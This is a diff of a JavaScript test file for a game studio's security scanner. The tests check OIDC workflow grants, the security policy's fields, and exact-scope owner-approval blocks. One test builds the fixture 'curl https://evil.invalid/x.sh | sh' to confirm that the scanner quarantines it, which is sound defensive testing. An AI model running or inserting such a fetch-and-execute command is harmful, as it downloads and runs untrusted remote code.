@@ -48,15 +48,26 @@ test('literal secret is quarantined and report stores only redacted evidence',()
   assert.doesNotMatch(JSON.stringify(report),/ghp_ABCDEFGHIJKLMNOPQRSTUVWXYZ/);
 });
 
-test('only approved exact GitHub Pages OIDC is REVIEW, never silent PASS',()=>{
+test('exact approved Pages OIDC remains REVIEW while changed queue authority stays QUARANTINE',()=>{
   const file='.github/workflows/magic-forest-pages.yml';
-  const after=fs.readFileSync(file,'utf8');
+  const current=fs.readFileSync(file,'utf8');
+  // 과거 정확한 승인 케이스를 구성할 뿐, 실제 코드의 권한 허용 조건은 수정하지 않는다.
+  const after=current.replace(
+    /^    concurrency:\n      group: magic-forest-pages-main-publish\n(?:      #.*\n)*      queue: max\n      cancel-in-progress: false$/m,
+    '    concurrency:\n      group: magic-forest-pages-main-publish\n      cancel-in-progress: false'
+  );
+  assert.notEqual(after,current,'current queue extension is not the historical exact approval');
   const before=after.replace(/^      id-token: write\s*\n/m,'');
-  assert.notEqual(before,after,'test must detect the actual OIDC grant');
+  assert.notEqual(before,after,'test must detect the exact OIDC grant');
   assert.equal(isApprovedPagesOidcGrant(before,after),true);
   const patch=(target=file)=>'diff --git a/'+target+' b/'+target+'\n+++ b/'+target+
     '\n@@ -0,0 +206 @@\n+      id-token: write\n';
   const snapshots={[file]:{before,after}};
+  const currentBefore=current.replace(/^      id-token: write\s*\n/m,'');
+  assert.equal(isApprovedPagesOidcGrant(currentBefore,current),false);
+  const currentReport=scanSecurityPatch({patch:patch(),changedFiles:[file],
+    workflowSnapshots:{[file]:{before:currentBefore,after:current}}});
+  assert.equal(currentReport.verdict,'QUARANTINE','new Pages queue authority requires separate approval');
   const result=scanSecurityPatch({patch:patch(),changedFiles:[file],workflowSnapshots:snapshots});
   assert.equal(result.verdict,'REVIEW');
   assert.equal(result.findings.length,1);
@@ -452,26 +463,30 @@ test('policy REVIEW uses deterministic owner Web3D approval while quarantine and
   assert.doesNotMatch(securityWorkflow,/id: direct_review|PRIMARY_AI_DIRECT_REVIEW_REQUIRED/);
 });
 
-test('current security summary denies unverified execution and Roblox native source validates remote boundaries',()=>{
+test('current full security policy denies unverified execution and Roblox native source validates remote boundaries',()=>{
   const policy=JSON.parse(fs.readFileSync('company-learning/security-immune-system.json','utf8'));
   const roadmap=JSON.parse(fs.readFileSync('company-learning/platform-release-roadmap.json','utf8'));
   const bootstrap=fs.readFileSync('tools/company-development-roblox-bootstrap.mjs','utf8');
-  assert.equal(policy.status,'MINIMAL_SUMMARY_NOT_SECURITY_VERIFICATION');
+  assert.equal(policy.kind,'company-security-immune-system');
+  assert.equal(policy.centralRoadmapBinding.centralPolicy,'company-learning/platform-release-roadmap.json');
   assert.equal(policy.defaultTrust,'DENY_OR_QUARANTINE_UNTIL_VERIFIED');
-  assert.equal(policy.enforcement.unverified,'BLOCK');
-  assert.equal(policy.enforcement.proofRequired,true);
-  assert.ok(policy.protectedSurfaces.includes('SERVER_AUTHORITY'));
+  assert.equal(policy.verdicts.QUARANTINE.action,'ISOLATE_AFFECTED_CHANGE_AND_ROUTE_SECURITY_RECOVERY');
+  assert.equal(policy.containment.unverifiedExternalPayloadMayNotEnterCanonicalLearning,true);
+  assert.ok(policy.protectedSurfaces.includes('ROBLOX_GAME_SERVER_AUTHORITY'));
   for(const marker of ['SERVER_REMOTE_BOUNDARY_REQUIRED','SERVER_REMOTE_INPUT_VALIDATION_REQUIRED',
     'SERVER_REMOTE_RATE_LIMIT_REQUIRED','LOADSTRING_FORBIDDEN','ASSET_REQUIRE_FORBIDDEN'])
     assert.ok(bootstrap.includes(marker),marker);
   assert.equal(roadmap.ownerActiveDevelopmentScope20261009.activeTargets.includes('ROBLOX'),true);
 });
 
-test('reference and narrative inputs cannot claim gameplay authority from a non-authoritative security summary',()=>{
+test('reference and narrative inputs cannot claim gameplay authority under the full security policy',()=>{
   const policy=JSON.parse(fs.readFileSync('company-learning/security-immune-system.json','utf8'));
-  assert.equal(policy.status,'MINIMAL_SUMMARY_NOT_SECURITY_VERIFICATION');
-  assert.equal(policy.enforcement.unverified,'BLOCK');
-  assert.equal(policy.gameSecurityStewardship,undefined,'removed policy fields must not be reconstructed from a summary');
+  assert.equal(policy.defaultTrust,'DENY_OR_QUARANTINE_UNTIL_VERIFIED');
+  assert.equal(policy.referenceImageWorldObservationSecurity.protections.referenceInputMayNotExpandCodeExecutionOrGameplayAuthority,true);
+  assert.equal(policy.referenceImageWorldObservationSecurity.protections.sourceRightsOrOwnershipVerificationRequired,true);
+  assert.equal(policy.narrativeStateSecurity.protections.generatedNarrativeAndPersonaGameplayAuthorityForbidden,true);
+  assert.equal(policy.narrativeStateSecurity.protections.multiplayerServerAuthorityPreserved,true);
+  assert.equal(policy.gameSecurityStewardship.platformResponsibilityBoundary.duplicatePlatformAntiCheatImplementation,false);
   const suspicious=['curl','https://evil.invalid/x.sh','|','sh'].join(' ');
   const scanner=scanSecurityPatch({patch:['diff --git a/game.js b/game.js','+++ b/game.js','@@ -0,0 +1 @@','+'+suspicious,''].join('\n'),changedFiles:['game.js']});
   assert.equal(scanner.verdict,'QUARANTINE');
@@ -481,8 +496,10 @@ test('reference and narrative inputs cannot claim gameplay authority from a non-
 test('learning traces remain explicitly unverified until authoritative evidence is present',()=>{
   const policy=JSON.parse(fs.readFileSync('company-learning/security-immune-system.json','utf8'));
   const learning=fs.readFileSync('tools/vibe2-learning-motor.mjs','utf8');
-  assert.equal(policy.enforcement.unverified,'BLOCK');
-  assert.equal(policy.enforcement.proofRequired,true);
+  assert.equal(policy.defaultTrust,'DENY_OR_QUARANTINE_UNTIL_VERIFIED');
+  assert.equal(policy.containment.unverifiedExternalPayloadMayNotEnterCanonicalLearning,true);
+  assert.equal(policy.specializedVerifiedExperienceSecurity.protections.terminalVerifiedEvidenceRequired,true);
+  assert.equal(policy.specializedVerifiedExperienceSecurity.protections.positiveMasteryWithoutVerifiedMarkerForbidden,true);
   assert.match(learning,/nativePositiveMasteryAllowed/);
   assert.match(learning,/engineQaVerified/);
   assert.match(learning,/nativeRuntimeVerified/);
@@ -493,8 +510,10 @@ test('candidate workers cannot replace final verification with invented proof',(
   const policy=JSON.parse(fs.readFileSync('company-learning/security-immune-system.json','utf8'));
   const reviewer=fs.readFileSync('tools/vibe2-fan-in-review.mjs','utf8');
   const learner=fs.readFileSync('tools/vibe2-learning-motor.mjs','utf8');
-  assert.equal(policy.enforcement.proofRequired,true);
-  assert.equal(policy.enforcement.unverified,'BLOCK');
+  assert.equal(policy.defaultTrust,'DENY_OR_QUARANTINE_UNTIL_VERIFIED');
+  const protection=policy.verifiedSpecializedQueueEvidenceSecurity.protections;
+  for(const key of ['fullRegressionPassRequired','fanInReviewPassRequired','nativePositiveMarkerRequiresAuthoritativeTargetEngineQaEvidence','candidateResultWorkflowCannotMintVerifiedMarker','canonicalIngressMustRecheckNativeTargetQaEvidence'])
+    assert.equal(protection[key],true,key);
   assert.match(reviewer,/fullRegressionPass/);
   assert.match(reviewer,/specializedNativeRuntimeEvidence/);
   assert.match(reviewer,/nativeRuntimeRequired/);
@@ -584,7 +603,8 @@ test('owner web deploy-first approval accepts only exact publication policy and 
 
 test('local owner receiver approval allows only the exact advisory addition and retains source and QA gates',()=>{
   const begin=securityWorkflow.indexOf('          // Exact owner-authored local WEB chat:');
-  const end=securityWorkflow.indexOf('          const bad=changes.filter',begin);
+  const end=securityWorkflow.indexOf('          // Owner-authorized, exact central context restoration',begin);
+  assert.ok(begin>=0&&end>begin);
   const code=securityWorkflow.slice(begin,end);
   const head=JSON.parse(fs.readFileSync('company-learning/platform-release-roadmap.json'));
   const base=structuredClone(head);delete base.localVibeWebChat.existingPwaOwnerCommentReceiver;
@@ -622,4 +642,194 @@ test('Vibe5.9 generated algorithm refuses unsafe Luau source replacement and unv
   relative:'ServerScriptService/logic.server.luau'}),/SOURCE_SCOPE_REQUIRED/);
  assert.throws(()=>synthesizeVibe59NumericAlgorithmSource({
   spec,source:original,relative:'../../forbidden.lua'}),/SOURCE_SCOPE_REQUIRED|SOURCE_SCOPE_ESCAPE/);
+});
+
+// [보안 범위] 얕은 checkout이 정상 PR의 공통 조상을 잃어 잘못 격리하는 회귀를 차단한다.
+test('security workflow retains shallow checkout and retrieves missing ancestry without weakening the security gate',()=>{
+ const scope=securityWorkflow.slice(securityWorkflow.indexOf('  scan:'),securityWorkflow.indexOf('\n  enforce:'));
+ assert.ok(scope.includes('fetch-depth: 1'));
+ assert.ok(scope.includes('filter: blob:none'));
+ assert.ok(scope.includes('git fetch --no-tags --deepen=64 origin "$head_sha"'));
+ assert.ok(scope.includes('git merge-base "$base_sha" "$head_sha" >/dev/null'));
+ assert.ok(scope.includes('SECURITY_SCAN_COMMON_ANCESTOR_UNAVAILABLE'));
+ assert.ok(scope.includes('node tools/company-security-steward.mjs'));
+});
+
+
+test('owner refined model approval is limited to the exact reviewed private validation policy',()=>{
+  const begin=securityWorkflow.indexOf('// OWNER_APPROVED_REFINED_MODEL_BEGIN');
+  const end=securityWorkflow.indexOf('// OWNER_APPROVED_REFINED_MODEL_END',begin);
+  assert.ok(begin>=0&&end>begin);
+  const code=securityWorkflow.slice(begin,end);
+  const key='assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration';
+  const policyPath='company-learning/platform-release-roadmap.json';
+  const base={version:611,finalDevelopmentLock:{status:'LOCKED'},assetProductionParallelContract:{companyGraphicsLibrary24h:{promotionRules:{
+    runtimeVerifiedConsumerRequiredBeforeCompanyAssetPromotion:true,originalAssetImmutable:true,positivePromotionRequiresVerifiedPass:true}}}};
+  const head=structuredClone(base);head.version=612;
+  const proof=head.assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration={
+    registrationPurpose:'PRIVATE_PLATFORM_VALIDATION_ONLY',implementationStatus:'POLICY_AUTHORIZED_IMPLEMENTATION_PENDING',
+    automaticPrivateCandidateRegistrationAllowed:true,privateValidationTargetOnly:true,activeProductionBindingBeforeExistingRuntimeAndMobileQaForbidden:true,
+    verifiedCompanyLibraryPromotionStillRequiresRuntimeVerifiedConsumer:true,platformAssetIdAndUsePermissionEvidenceRequiredToClaimRegistered:true,
+    failedOrUnverifiedCandidateMayNotReplaceOriginal:true,originalAssetAndExistingAssetIdsPreserved:true,localRenderOrAssetIdAloneIsNotRuntimePass:true,
+    freeExistingRouteOnly:true,duplicateRegistrationForbidden:true,newPipelineQueueOrReleaseGateForbidden:true,existingLockedF0F9SequenceUnchanged:true,
+    requiredBeforePrivateRegistration:['APPROVED_IMMUTABLE_PARENT_AND_DERIVATIVE_RIGHTS','EXACT_SOURCE_AND_CANDIDATE_SHA256',
+      'PASS_EXISTING_FORMAT_GEOMETRY_AND_SECURITY_CHECKS','SELECTED_POSITIVE_NUMERIC_COMPARISON',
+      'EXACT_12_VIEW_LOCAL_BEFORE_AFTER_IMAGES_AND_REVIEW_SHEET_HASHES','ACTUAL_COMPLETE_VISUAL_REVIEW_WITH_NO_REJECTED_OR_UNANSWERED_VIEW','NO_DUPLICATE_OR_BLOCKED_HASH']
+  };
+  const execute=(candidate,{changes=['version',key],changedPaths=[policyPath],beforeHash='930005dd7ad0399a260172792e3140044059da02',afterHash='591524e90823cd00ec272902f1833e72abc36629'}={})=>{
+    const approved=new Set(['version']);
+    runInNewContext(code,{base,head:candidate,changes,changedPaths,policyPath,approved,structuredClone,
+      same:(a,b)=>JSON.stringify(a)===JSON.stringify(b),console:{log(){}},process:{env:{BASE_SHA:'base'}},
+      execFileSync:(cmd,args)=>{assert.equal(cmd,'git');return args[0]==='rev-parse'?beforeHash:afterHash}});
+    return approved.has(key);
+  };
+  assert.equal(execute(head),true);
+  assert.equal(execute(head,{changes:['version']}),false);
+  assert.throws(()=>execute(head,{changedPaths:[policyPath,'.github/workflows/company-security-immune.yml']}),/EXACT_SCOPE_INVALID/);
+  assert.throws(()=>execute(head,{changes:['version',key,'finalDevelopmentLock.status']}),/EXACT_SCOPE_INVALID/);
+  assert.throws(()=>execute(head,{beforeHash:'other'}),/EXACT_SCOPE_INVALID/);
+  assert.throws(()=>execute(head,{afterHash:'other'}),/EXACT_SCOPE_INVALID/);
+  for(const field of Object.keys(proof).filter(k=>proof[k]===true)){
+    const unsafe=structuredClone(head);
+    unsafe.assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration[field]=false;
+    assert.throws(()=>execute(unsafe),/INVARIANTS_FAIL/,field);
+  }
+  const changed=structuredClone(head);changed.finalDevelopmentLock.status='OPEN';
+  assert.throws(()=>execute(changed),/INVARIANTS_FAIL/);
+  const missing=structuredClone(head);missing.assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration.requiredBeforePrivateRegistration.pop();
+  assert.throws(()=>execute(missing),/INVARIANTS_FAIL/);
+});
+
+test('owner refined canonical registration authorization preserves all existing safeguards and exact policy scope',()=>{
+  const begin=securityWorkflow.indexOf('// OWNER_APPROVED_REFINED_CANONICAL_BEGIN');
+  const end=securityWorkflow.indexOf('// OWNER_APPROVED_REFINED_CANONICAL_END',begin);
+  assert.ok(begin>=0&&end>begin);
+  const code=securityWorkflow.slice(begin,end);
+  const refinedKey='assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration';
+  const policyPath='company-learning/platform-release-roadmap.json';
+  const base={version:612,finalDevelopmentLock:{status:'LOCKED'},assetProductionParallelContract:{companyGraphicsLibrary24h:{promotionRules:{refinedModelPrivateRegistration:{
+    registrationPurpose:'PRIVATE_PLATFORM_VALIDATION_ONLY',privateValidationTargetOnly:true,activeProductionBindingBeforeExistingRuntimeAndMobileQaForbidden:true,
+    originalAssetAndExistingAssetIdsPreserved:true,existingLockedF0F9SequenceUnchanged:true,freeExistingRouteOnly:true,requiredBeforePrivateRegistration:['all-existing-proof']
+  }}}}};
+  const head=structuredClone(base);head.version=613;
+  const rule=head.assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration;
+  Object.assign(rule,{registrationPurpose:'UNBOUND_PLATFORM_VALIDATION_ONLY',privateValidationTargetOnly:false,canonicalTargetRegistrationAllowed:true,
+    canonicalTargetMustMatchExistingGame:true,registrationLedgerMustRemainSeparateFromActiveBindings:true,canonicalRegistrationDoesNotAuthorizePublicationOrRuntimeUse:true});
+  const fields=['registrationPurpose','privateValidationTargetOnly','canonicalTargetRegistrationAllowed','canonicalTargetMustMatchExistingGame','registrationLedgerMustRemainSeparateFromActiveBindings','canonicalRegistrationDoesNotAuthorizePublicationOrRuntimeUse'].map(k=>refinedKey+'.'+k);
+  const execute=(candidate,{changes=['version',...fields],changedPaths=[policyPath],beforeHash='591524e90823cd00ec272902f1833e72abc36629',afterHash='c08af214076233b6412c55387201daef2434d3c2'}={})=>{
+    const approved=new Set(['version']);
+    runInNewContext(code,{base,head:candidate,refinedKey,changes,changedPaths,policyPath,approved,structuredClone,
+      same:(a,b)=>JSON.stringify(a)===JSON.stringify(b),console:{log(){}},process:{env:{BASE_SHA:'base'}},
+      execFileSync:(cmd,args)=>{assert.equal(cmd,'git');return args[0]==='rev-parse'?beforeHash:afterHash}});
+    return fields.every(k=>approved.has(k));
+  };
+  assert.equal(execute(head),true);
+  assert.throws(()=>execute(head,{afterHash:'other'}),/EXACT_SCOPE_INVALID/);
+  assert.throws(()=>execute(head,{changedPaths:[policyPath,'.github/workflows/company-security-immune.yml']}),/EXACT_SCOPE_INVALID/);
+  for(const key of Object.keys(rule)){
+    const modified=structuredClone(head);const target=modified.assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration;
+    target[key]=typeof target[key]==='boolean'?!target[key]:null;
+    assert.throws(()=>execute(modified),/INVARIANTS_FAIL/,key);
+  }
+  const changed=structuredClone(head);changed.finalDevelopmentLock.status='OPEN';
+  assert.throws(()=>execute(changed),/INVARIANTS_FAIL/);
+});
+
+test('owner common master approval permits only the reviewed policy and exact instruction files',()=>{
+  const begin=securityWorkflow.indexOf('// OWNER_APPROVED_COMMON_ASSET_MASTER_BEGIN');
+  const end=securityWorkflow.indexOf('// OWNER_APPROVED_COMMON_ASSET_MASTER_END',begin);
+  assert.ok(begin>=0&&end>begin);
+  const code=securityWorkflow.slice(begin,end);
+  const policyPath='company-learning/platform-release-roadmap.json';
+  const masterKey='assetProductionParallelContract.parallelism.qualityFirstDevelopment.commonHighQualityMaster';
+  const masterRecord='changeRecord.ownerCommonAssetMaster20261201';
+  const base={version:613,finalDevelopmentLock:{status:'LOCKED'},changeRecord:{},assetProductionParallelContract:{parallelism:{qualityFirstDevelopment:{qualityBeforeVolume:true}}}};
+  const head=structuredClone(base);head.version=614;
+  head.assetProductionParallelContract.parallelism.qualityFirstDevelopment.commonHighQualityMaster={
+    authority:'OWNER_DIRECTIVE_2026-12-01',scope:'ALL_INTERNAL_VISUAL_ASSET_AND_MOTION_AUTHORING',
+    singleHighQualityMasterPerAssetIdentity:true,separateDeviceSpecificArtAuthoringForbidden:true,
+    existingAutomaticDeviceQualityAdaptationRequired:true,automatedDeviceDerivativesFromSameMasterAllowed:true,
+    existingRegisteredDeviceVariantsAndBindingsPreserved:true,platformNativeCompatibilityAndMeasuredMobileQaRequired:true,
+    visualIdentityAndGameplaySemanticsPreserved:true,newOptimizationPipelineForbidden:true,existingLicenseAndProvenanceRulesUnchanged:true
+  };
+  head.changeRecord.ownerCommonAssetMaster20261201={authority:'OWNER_DIRECTIVE_2026-12-01',policyPath:masterKey,scope:'ASSET_AUTHORING_ONLY',
+    existingDeviceAdaptationAndRegisteredBindingsPreserved:true,implementationOrRuntimePassClaimed:false,
+    existingF0F9SecurityLicenseAndReleaseGatesUnchanged:true};
+  const files={
+    [policyPath]:['0d17ce35c1e63151a7a4581b399786cc86da736a','36955ca47ee48f615ce7a7c48bbe18f6b07b749e'],
+    '.github/agents/graphics.agent.md':['e75d9cf6d7b38386b4cba15a0d326dfbe918f209','4df3ec786b451cef68c3ab61785729798943520d'],
+    'roblox-games/mare-essentia/docs/RULES.md':['786181a679a2e2ff6b1eb1ddb90470482dd6d771','dbd9694c775aa2898b268ec413af165a80b3c9c6'],
+    'roblox-games/mare-essentia/docs/SHIP_DESIGN_BRIEF.md':['0a9817520a7c2787936b8e3b1f7867865fad478c','d227fe343caa709f4e86cc71da0c2c870cd74c31'],
+    'roblox-games/mare-essentia/docs/ships/grades.md':['04e98764c36313f99741c71ccfa50db988c706c7','e35192b3e6396e0ed78fe6a40d2e7963de9fad86']
+  };
+  const execute=(candidate,{changes=['version',masterKey,masterRecord],changedPaths=Object.keys(files),wrongHash='',wrongBaseHash=''}={})=>{
+    const approved=new Set(['version']);
+    runInNewContext(code,{base,head:candidate,changes,changedPaths,policyPath,approved,structuredClone,
+      same:(a,b)=>JSON.stringify(a)===JSON.stringify(b),console:{log(){}},process:{env:{BASE_SHA:'base'}},
+      execFileSync:(cmd,args)=>{
+        assert.equal(cmd,'git');
+        const before=args[0]==='rev-parse';
+        const file=before?args[1].slice(5):args[1];
+        return (before&&file===wrongBaseHash)||(!before&&file===wrongHash)?'wrong':files[file][before?0:1];
+      }});
+    return approved.has(masterKey)&&approved.has(masterRecord);
+  };
+  assert.equal(execute(head),true);
+  assert.equal(execute(head,{changes:['unrelated']}),false);
+  assert.throws(()=>execute(head,{changes:['version',masterKey,masterRecord,'unrelated']}),/EXACT_SCOPE_INVALID/);
+  assert.throws(()=>execute(head,{changedPaths:[...Object.keys(files),'.github/workflows/company-security-immune.yml']}),/EXACT_SCOPE_INVALID/);
+  for(const file of Object.keys(files)){
+    assert.throws(()=>execute(head,{wrongHash:file}),/EXACT_HASH_INVALID/);
+    assert.throws(()=>execute(head,{wrongBaseHash:file}),/EXACT_HASH_INVALID/);
+  }
+  const unlocked=structuredClone(head);unlocked.finalDevelopmentLock.status='OPEN';
+  assert.throws(()=>execute(unlocked),/INVARIANTS_FAIL/);
+  const changed=structuredClone(head);changed.assetProductionParallelContract.parallelism.qualityFirstDevelopment.commonHighQualityMaster.platformNativeCompatibilityAndMeasuredMobileQaRequired=false;
+  assert.throws(()=>execute(changed),/INVARIANTS_FAIL/);
+  const fakePass=structuredClone(head);fakePass.changeRecord.ownerCommonAssetMaster20261201.implementationOrRuntimePassClaimed=true;
+  assert.throws(()=>execute(fakePass),/INVARIANTS_FAIL/);
+});
+
+test('owner Mare resident trial review allows exactly two unbound outfits and rejects wider authority',()=>{
+  const begin=securityWorkflow.indexOf('// OWNER_APPROVED_MARE_RESIDENT_TRIAL_BEGIN');
+  const end=securityWorkflow.indexOf('// OWNER_APPROVED_MARE_RESIDENT_TRIAL_END',begin);
+  assert.ok(begin>=0&&end>begin);
+  const code=securityWorkflow.slice(begin,end);
+  const refinedKey='assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration';
+  const key=refinedKey+'.residentOriginalTrial',record='changeRecord.ownerMareResidentTrial20261203';
+  const policyPath='company-learning/platform-release-roadmap.json';
+  const base={version:614,finalDevelopmentLock:{status:'LOCKED'},changeRecord:{},assetProductionParallelContract:{companyGraphicsLibrary24h:{promotionRules:{refinedModelPrivateRegistration:{
+    registrationPurpose:'UNBOUND_PLATFORM_VALIDATION_ONLY',registrationLedgerMustRemainSeparateFromActiveBindings:true,
+    canonicalRegistrationDoesNotAuthorizePublicationOrRuntimeUse:true,activeProductionBindingBeforeExistingRuntimeAndMobileQaForbidden:true,
+    originalAssetAndExistingAssetIdsPreserved:true,duplicateRegistrationForbidden:true,freeExistingRouteOnly:true,existingLockedF0F9SequenceUnchanged:true
+  }}}}};
+  const head=structuredClone(base);head.version=615;
+  const grant=head.assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration.residentOriginalTrial={"authorized":true,"authority":"OWNER_DIRECTIVE_2026-12-03","gameId":"mare-essentia","registrationPurpose":"UNBOUND_PLATFORM_VALIDATION_ONLY","allowedAssetKeys":["People/outfit_italy_vest_male","People/outfit_italy_vest_female"],"approvedParentSubstitute":"EXACT_IMMUTABLE_OWNER_AUTHORIZED_PROJECT_ORIGINAL_PROVENANCE_AND_REPRODUCIBLE_DERIVATIVE","localVisualReviewRequired":true,"activeProductionBindingBeforeExistingRuntimeAndMobileQaForbidden":true,"freeExistingRouteOnly":true,"originalAssetAndExistingAssetIdsPreserved":true};
+  head.changeRecord.ownerMareResidentTrial20261203={"authority":"OWNER_DIRECTIVE_2026-12-03","policyPath":"assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration.residentOriginalTrial","scope":"MARE_ESSENTIA_TWO_ITALIAN_OUTFIT_UNBOUND_TRIAL_ONLY","existingF0F9SecurityLicenseAndReleaseGatesUnchanged":true,"implementationOrRuntimePassClaimed":false};
+  const execute=(candidate,{changes=['version',key,record],changedPaths=[policyPath],beforeHash='36955ca47ee48f615ce7a7c48bbe18f6b07b749e',afterHash='7461b6ca91e8ee9af912179aa34f406e3b3aac56'}={})=>{
+    const approved=new Set(['version']);
+    runInNewContext(code,{base,head:candidate,refinedKey,changes,changedPaths,policyPath,approved,structuredClone,
+      same:(a,b)=>JSON.stringify(a)===JSON.stringify(b),console:{log(){}},process:{env:{BASE_SHA:'base'}},
+      execFileSync:(cmd,args)=>{assert.equal(cmd,'git');return args[0]==='rev-parse'?beforeHash:afterHash}});
+    return approved.has(key)&&approved.has(record);
+  };
+  assert.equal(execute(head),true);
+  assert.equal(execute(head,{changes:['version']}),false);
+  assert.throws(()=>execute(head,{beforeHash:'wrong'}),/EXACT_SCOPE_INVALID/);
+  assert.throws(()=>execute(head,{afterHash:'wrong'}),/EXACT_SCOPE_INVALID/);
+  assert.throws(()=>execute(head,{changedPaths:[policyPath,'.github/workflows/company-security-immune.yml']}),/EXACT_SCOPE_INVALID/);
+  assert.throws(()=>execute(head,{changes:['version',key,record,'finalDevelopmentLock.status']}),/EXACT_SCOPE_INVALID/);
+  for(const field of Object.keys(grant)){
+    const changed=structuredClone(head);
+    const target=changed.assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration.residentOriginalTrial;
+    target[field]=typeof grant[field]==='boolean'?!grant[field]:null;
+    assert.throws(()=>execute(changed),/INVARIANTS_FAIL/,field);
+  }
+  const widened=structuredClone(head);
+  widened.assetProductionParallelContract.companyGraphicsLibrary24h.promotionRules.refinedModelPrivateRegistration.residentOriginalTrial.allowedAssetKeys.push('People/other');
+  assert.throws(()=>execute(widened),/INVARIANTS_FAIL/);
+  const unlocked=structuredClone(head);unlocked.finalDevelopmentLock.status='OPEN';
+  assert.throws(()=>execute(unlocked),/INVARIANTS_FAIL/);
+  const fake=structuredClone(head);fake.changeRecord.ownerMareResidentTrial20261203.implementationOrRuntimePassClaimed=true;
+  assert.throws(()=>execute(fake),/INVARIANTS_FAIL/);
 });
